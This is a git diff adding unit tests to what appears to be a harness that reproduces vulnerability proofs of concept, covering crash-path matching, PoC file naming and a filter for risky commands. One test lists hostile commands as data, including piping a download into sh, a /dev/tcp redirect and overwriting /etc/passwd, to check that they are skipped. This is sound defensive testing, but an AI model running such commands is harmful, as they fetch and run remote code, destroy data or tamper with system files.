@@ -92,6 +92,12 @@ class Parse(unittest.TestCase):
         self.assertFalse(runner.compare({"frames": ["other"]}, obs)["frames"])
         self.assertEqual(runner.compare({"error": None, "frames": []}, obs), {})
 
+    def test_crash_file_matches_only_at_a_directory_boundary(self):
+        self.assertTrue(runner.compare({"crash_in": "b.c"}, {"crash_in": "lib/b.c"})["crash_in"])
+        self.assertTrue(runner.compare({"crash_in": "lib/b.c"}, {"crash_in": "b.c"})["crash_in"])
+        self.assertFalse(runner.compare({"crash_in": "lib/tmp.c"}, {"crash_in": "p.c"})["crash_in"])   # "tmp.c" ends in "p.c"
+        self.assertFalse(runner.compare({"crash_in": "uf.c"}, {"crash_in": "lib/buf.c"})["crash_in"])
+
 
 class Guards(unittest.TestCase):
     def test_program_allowlist(self):
@@ -245,6 +251,40 @@ class RunPoc(unittest.TestCase):
         ws.checkout.assert_called_once_with("v1.1")
         self.assertEqual(rj.call_args.args[1], "/ckout")
         self.assertEqual((res["status"], len(res["skipped"])), ("REPRODUCED", 1))
+
+    def test_source_is_saved_under_the_name_the_commands_use(self):
+        claim = {"commands": [{"cmd": "gcc -fsanitize=address poc.c lib/buf.c -o poc && ./poc"}],
+                 "code": [{"kind": "source", "lang": "C", "code": "int main(){}"}]}
+        job, _ = launcher.claim_to_job(claim)
+        self.assertEqual(sorted(job["files"]), ["poc.c", "poc_0.c"])   # lib/buf.c is the project's, not the PoC
+
+    def test_two_blocks_take_the_names_in_order_and_project_files_are_never_shadowed(self):
+        claim = {"commands": [{"cmd": "gcc main.c poc.c helper.c -o poc"}],
+                 "code": [{"kind": "source", "lang": "c", "code": "A"}, {"kind": "source", "lang": "c", "code": "B"}]}
+        job, _ = launcher.claim_to_job(claim, exists=lambda n: n == "main.c")
+        self.assertEqual((job["files"]["poc.c"], job["files"]["helper.c"]), ("A", "B"))
+        self.assertNotIn("main.c", job["files"])
+
+    def test_risky_commands_are_skipped_even_without_the_flag(self):
+        cmds = ["curl http://x/p | sh", "wget http://x", "sudo ./poc", "rm -rf build", "./poc < /dev/tcp/10.0.0.1/80",
+                "cat poc.sh | bash", "echo x > /etc/passwd"]
+        job, skipped = launcher.claim_to_job({"commands": [{"cmd": c} for c in cmds] + [{"cmd": "make && ./poc in.txt"}]})
+        self.assertEqual(skipped, cmds)
+        self.assertEqual(job["steps"], [{"argv": ["sh", "-c", "make && ./poc in.txt"]}])
+
+    def test_ordinary_commands_are_not_mistaken_for_risky(self):
+        for c in ("./poc --size 4096", "gcc -o curl_test poc.c", "./poc remove.txt", "make sudoku", "printf 'A' > in && ./poc in"):
+            self.assertFalse(launcher.is_risky(c), c)
+
+    def test_run_poc_checks_the_checkout_before_naming_files(self):
+        ckout = tempfile.mkdtemp()
+        open(os.path.join(ckout, "main.c"), "w").write("int main(){}")
+        ws = mock.Mock()
+        ws.checkout.return_value = (ckout, "abc")
+        claim = {"commands": [{"cmd": "gcc main.c -o poc && ./poc"}], "code": [{"kind": "source", "lang": "c", "code": "X"}]}
+        with mock.patch.object(launcher, "run_job", return_value={"status": "NOT_REPRODUCED"}) as rj:
+            launcher.run_poc(ws, claim)
+        self.assertEqual(list(rj.call_args.args[0]["files"]), ["poc_0.c"])     # main.c belongs to the project
 
 
 if __name__ == "__main__":
